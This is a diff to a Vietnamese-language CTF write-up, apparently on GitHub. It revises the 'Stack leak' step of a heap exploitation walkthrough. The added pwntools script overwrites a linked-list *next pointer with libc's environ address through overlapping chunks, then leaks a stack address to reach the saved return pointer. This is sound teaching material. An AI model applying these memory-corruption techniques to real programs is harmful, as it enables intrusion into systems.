@@ -246,14 +246,33 @@ Lúc này đã có được địa chỉ libc:
 <img width="950" height="701" alt="image" src="https://github.com/user-attachments/assets/bc5fa8dc-c083-4894-90ea-cff4c429afee" />
 
 ## 3. Stack leak
-Khi đã có libc base thì có thể gọi system nhưng trước tiên cần có nơi để ghi đè chuyển hướng. Vì đã có libc nên có thể tìm libc.sym['environ'] để leak stack.
-Khi đã có stack thì tính offset đến saved rip để ghi đè.
+Đã có libc base để gọi system nhưng trước tiên cần có nơi để thực thi. Có thể tìm libc.sym['environ'] để leak stack rồi tính offset đến saved rip để ghi đè.
 
-Ta có thể ghi đè libc.sym['environ'] vào 1 con trỏ `*next` để đăng nhập và in dữ liệu tài khoản ra. nãy ta đã overlap 0x701 lên các chunk nhỏ phía sau.
+Nãy ta đã overlap 0x701 lên các chunk nhỏ phía sau.
 Nếu gọi `contact_admin()` thì có thể ghi đè các chunk chunk nhỏ trong phạm vi 0x200.
 
-<img width="617" height="907" alt="image" src="https://github.com/user-attachments/assets/4c05d690-7139-4217-b4e1-70b853af34e3" />
+<img width="662" height="871" alt="image" src="https://github.com/user-attachments/assets/24fbaaed-3efb-4878-966d-e90bd9d46c6f" />
 
+Tức ta hoàn toàn có khả năng ghi đè các con trỏ `*next` và `*prev`. Sau đó gọi lệnh đăng nhập rồi in dữ liệu ra.
+
+- Script:
+```py
+payload=b'A'*8
+payload+=p64(libc.sym['environ']-0x40)   //ghi đè con trỏ *next
+p.sendlineafter(b'choice:',b'10')
+p.sendlineafter(b'you?',payload)
+p.sendlineafter(b'history?',b'0')
+
+p.sendlineafter(b'choice:',b'2')       //login
+p.sendafter(b'username:',b'\x00')
+p.sendafter(b'password:',b'\x00')
+p.sendlineafter(b'choice:',b'5')      //show_account_info()
+
+p.recvuntil(b'Phone: ')
+stack_leak=u64(p.recv(6)+b'\x00\x00')
+saved_rbp=stack_leak-0x128
+log.info('stack leak:'+hex(stack_leak))
+```
 
 
 
